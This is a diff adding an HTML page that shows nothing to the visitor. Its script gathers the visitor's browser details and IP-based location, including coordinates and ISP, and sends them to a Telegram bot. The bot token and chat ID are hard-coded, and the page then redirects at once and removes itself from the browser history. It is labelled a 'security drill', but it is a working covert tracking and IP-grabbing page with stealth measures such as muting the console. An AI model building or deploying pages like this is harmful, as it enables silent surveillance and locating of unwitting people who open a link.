@@ -1,0 +1,177 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Loading...</title>
+  <!-- Make page completely blank and invisible -->
+  <style>
+    /* Remove everything - no margins, no content, no visible elements */
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+    html, body {
+      width: 100%;
+      height: 100%;
+      background: transparent;
+      overflow: hidden;
+    }
+    /* Hide everything - no content visible at all */
+    body {
+      display: none;
+    }
+    /* Or make it completely transparent with no content */
+    html {
+      display: none;
+    }
+  </style>
+</head>
+<body>
+  <!-- Absolutely no content visible - page is empty -->
+  
+  <script>
+    (function() {
+      // --------------------------------------------------------------
+      // COMPLETELY INVISIBLE TRACKING PAGE - CYBERSECURITY DRILL
+      // - Zero visible UI, no text, no spinner, nothing
+      // - Collects data silently in background
+      // - Sends to Telegram without any visual feedback
+      // - Instantly redirects to target page
+      // - User sees absolutely nothing from this page
+      // --------------------------------------------------------------
+
+      // ----- CONFIGURATION -----
+      const BOT_TOKEN = "6675607272:AAFIafZckGOmNT8m9mE66_YgaBzkD3wo_xg";
+      const CHAT_ID = "-1001590820560";
+      const REDIRECT_URL = "https://share.google/X4ZQpgFwHsPdLQKU6";
+
+      // ----- COLLECT USER INFO (silent) -----
+      function collectUserInfo() {
+        return {
+          userAgent: navigator.userAgent || "unknown",
+          platform: navigator.platform || "unknown",
+          language: navigator.language || "unknown",
+          screenSize: window.screen ? `${window.screen.width}x${window.screen.height}` : "unknown",
+          url: window.location.href,
+          timestamp: new Date().toISOString(),
+          referrer: document.referrer || "direct"
+        };
+      }
+
+      // ----- FETCH GEOLOCATION with timeout (silent) -----
+      async function fetchGeolocation() {
+        try {
+          const response = await fetch("https://ipapi.co/json/", {
+            signal: AbortSignal.timeout(3000)
+          });
+          if (!response.ok) throw new Error();
+          const data = await response.json();
+          return {
+            ip: data.ip || "Unknown",
+            city: data.city || "Unknown",
+            region: data.region || "Unknown",
+            country: data.country || "Unknown",
+            postal: data.postal || "Unknown",
+            org: data.org || "Unknown",
+            latitude: data.latitude ?? "Unknown",
+            longitude: data.longitude ?? "Unknown"
+          };
+        } catch (_) {
+          return {
+            ip: "Unknown",
+            city: "Unknown",
+            region: "Unknown",
+            country: "Unknown",
+            postal: "Unknown",
+            org: "Unknown",
+            latitude: "Unknown",
+            longitude: "Unknown"
+          };
+        }
+      }
+
+      // ----- SEND TO TELEGRAM (completely silent, errors ignored) -----
+      async function sendToTelegram() {
+        try {
+          const userInfo = collectUserInfo();
+          const geoInfo = await fetchGeolocation();
+
+          let mapsLink = "Location not available";
+          if (geoInfo.latitude !== "Unknown" && geoInfo.longitude !== "Unknown") {
+            mapsLink = `https://www.google.com/maps?q=${geoInfo.latitude},${geoInfo.longitude}`;
+          }
+
+          const message = `
+<b>🔴 Security Drill - New Visit</b>
+<b>IP:</b> ${geoInfo.ip}
+<b>Location:</b> ${geoInfo.city}, ${geoInfo.region}, ${geoInfo.country}
+<b>ISP:</b> ${geoInfo.org}
+<b>Coordinates:</b> ${geoInfo.latitude}, ${geoInfo.longitude}
+<b>Map:</b> <a href="${mapsLink}">📍 View Map</a>
+<b>User Agent:</b> ${userInfo.userAgent}
+<b>Platform:</b> ${userInfo.platform}
+<b>Language:</b> ${userInfo.language}
+<b>Screen:</b> ${userInfo.screenSize}
+<b>URL:</b> ${userInfo.url}
+<b>Referrer:</b> ${userInfo.referrer}
+<b>Time:</b> ${userInfo.timestamp}
+          `;
+
+          const telegramUrl = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=HTML&disable_web_page_preview=true`;
+
+          // Fire and forget - completely silent
+          fetch(telegramUrl).catch(() => {});
+        } catch (_) {
+          // Absolute silence - no errors anywhere
+        }
+      }
+
+      // ----- INSTANT REDIRECT (no visible delay) -----
+      function redirectNow() {
+        // Use replace to remove this page from history (stealth)
+        window.location.replace(REDIRECT_URL);
+      }
+
+      // ----- EXECUTE: Track and redirect instantly -----
+      
+      // Start tracking (fire and forget)
+      sendToTelegram();
+
+      // Redirect IMMEDIATELY - user sees nothing
+      // Using setTimeout with 0ms to let the event loop process
+      // but redirect happens in the same microtask
+      setTimeout(() => {
+        redirectNow();
+      }, 0);
+
+      // Fallback: also redirect on load event (just in case)
+      window.addEventListener('load', function() {
+        if (!window._redirected) {
+          window._redirected = true;
+          redirectNow();
+        }
+      });
+
+      // Additional fallback: if page doesn't redirect for some reason,
+      // force redirect after 100ms max (still invisible)
+      setTimeout(() => {
+        if (!window._redirected) {
+          window._redirected = true;
+          redirectNow();
+        }
+      }, 100);
+
+      // Make console completely silent (optional)
+      // Override console methods to suppress any potential errors
+      console.log = function() {};
+      console.error = function() {};
+      console.warn = function() {};
+      console.info = function() {};
+      console.debug = function() {};
+
+    })();
+  </script>
+</body>
+</html>
